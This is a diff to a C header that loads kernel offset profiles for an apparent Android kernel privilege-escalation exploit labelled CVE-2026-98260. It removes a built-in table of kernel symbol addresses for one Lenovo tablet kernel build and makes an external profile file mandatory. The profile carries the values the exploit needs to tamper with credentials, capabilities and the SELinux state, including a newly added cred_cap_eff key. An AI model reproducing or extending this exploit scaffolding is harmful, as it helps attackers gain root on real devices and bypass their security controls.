@@ -8,14 +8,15 @@
  * CVE-2026-98260 kernel profile loader.
  *
  * Profiles are key=value text files shared with the app and the 99491
- * exploit (app/assets/profiles/<id>.profile).  When CVE_PROFILE points to a
- * profile file, that file is loaded and must match uname -r exactly;
- * otherwise the compiled fallback row below is used (still exact-release
- * pinned so a different build refuses to run).
+ * exploit (app/assets/profiles/<id>.profile).  CVE_PROFILE is required:
+ * without it, or when the file is invalid or its release does not match
+ * uname -r exactly, no profile is selected and the exploit refuses to run.
+ * There are no compiled-in default offsets.
  *
- * Required keys: release, timer_site, timer_low21, cred_low21, selinux_state.
- * Optional keys: display_name (label), verified, timer_alloc, task_site,
- * task_low21, root_user, init_user_ns, init_groups, init_ucounts.
+ * Required keys: release, timer_site, timer_low21, task_site, task_low21,
+ * cred_low21, selinux_state, root_user, init_user_ns, init_groups,
+ * init_ucounts, timer_alloc, cred_cap_eff.
+ * Optional keys: display_name (label), verified, trace_* event ids.
  * Unknown keys (for example the 99491 offsets) are ignored.
  */
 #ifndef CVE98260_KERNEL_PROFILE_H
@@ -47,38 +48,14 @@ struct cve98260_profile {
     unsigned long long init_groups;
     unsigned long long init_ucounts;
     unsigned long long timer_alloc;
-};
-
-/* sizeof(struct k_itimer) on the boot.img kernel (6.1.172). */
-#ifndef CVE98260_TIMER_ALLOC_FALLBACK
-#define CVE98260_TIMER_ALLOC_FALLBACK 0x108ULL
-#endif
-
-/* Built-in fallback profile (Lenovo TB375FC boot.img). */
-static const struct cve98260_profile cve98260_profiles[] = {
-    {
-        "6.1.172-android14-11-g1c369adfa332-ab16037590",
-        "boot.img 6.1.172-android14-11 (static adaptation by Shunyung Wang)",
-        0,
-        0, 0, 0, 0,
-        0xffffffc008192f80ULL, 0x192f80ULL,
-        0xffffffc0080aba1cULL, 0x0aba1cULL,
-        0x0e4b4cULL,
-        0xffffffc00a27c848ULL,
-        0xffffffc00a0505c0ULL,
-        0xffffffc00a050330ULL,
-        0xffffffc00a0518e0ULL,
-        0xffffffc00a051e48ULL,
-        CVE98260_TIMER_ALLOC_FALLBACK,
-    },
+    unsigned long long cred_cap_eff;
 };
 
 static const struct cve98260_profile *cve98260_active_profile;
 
 /* Required allocation size for the timer trace probe. */
 #define CVE98260_TIMER_ALLOC \
-    (cve98260_active_profile ? cve98260_active_profile->timer_alloc \
-                             : CVE98260_TIMER_ALLOC_FALLBACK)
+    (cve98260_active_profile ? cve98260_active_profile->timer_alloc : 0ULL)
 
 /* Storage for a profile loaded from CVE_PROFILE. */
 static char cve98260_loaded_release[256];
@@ -170,20 +147,22 @@ static int cve98260_profile_load_file(const char *path)
                 p->init_ucounts = v;
             else if (!strcmp(k, "timer_alloc"))
                 p->timer_alloc = v;
+            else if (!strcmp(k, "cred_cap_eff"))
+                p->cred_cap_eff = v;
         }
     }
     fclose(f);
     if (!have_release)
         return -1;
-    if (!p->timer_alloc)
-        p->timer_alloc = CVE98260_TIMER_ALLOC_FALLBACK;
     if (!cve98260_loaded_label[0])
         strncpy(cve98260_loaded_label, cve98260_loaded_release,
                 sizeof(cve98260_loaded_label) - 1);
     p->release = cve98260_loaded_release;
     p->label = cve98260_loaded_label;
-    if (!p->timer_site || !p->timer_low21 || !p->cred_low21 ||
-        !p->selinux_state)
+    if (!p->timer_site || !p->timer_low21 || !p->task_site ||
+        !p->task_low21 || !p->cred_low21 || !p->selinux_state ||
+        !p->root_user || !p->init_user_ns || !p->init_groups ||
+        !p->init_ucounts || !p->timer_alloc || !p->cred_cap_eff)
         return -1;
     return 0;
 }
@@ -192,22 +171,17 @@ static const struct cve98260_profile *cve98260_profile_select(void)
 {
     struct utsname u;
     const char *path = getenv("CVE_PROFILE");
-    size_t i;
 
     if (uname(&u) != 0)
         return NULL;
-    if (path && *path) {
-        /* An explicit profile must load and match this kernel exactly. */
-        if (cve98260_profile_load_file(path) != 0)
-            return NULL;
-        if (strcmp(u.release, cve98260_loaded_profile.release) != 0)
-            return NULL;
-        return &cve98260_loaded_profile;
-    }
-    for (i = 0; i < sizeof(cve98260_profiles) / sizeof(cve98260_profiles[0]); i++)
-        if (!strcmp(u.release, cve98260_profiles[i].release))
-            return &cve98260_profiles[i];
-    return NULL;
+    /* No compiled defaults: refuse unless CVE_PROFILE loads and matches. */
+    if (!path || !*path)
+        return NULL;
+    if (cve98260_profile_load_file(path) != 0)
+        return NULL;
+    if (strcmp(u.release, cve98260_loaded_profile.release) != 0)
+        return NULL;
+    return &cve98260_loaded_profile;
 }
 
 #endif /* CVE98260_KERNEL_PROFILE_H */
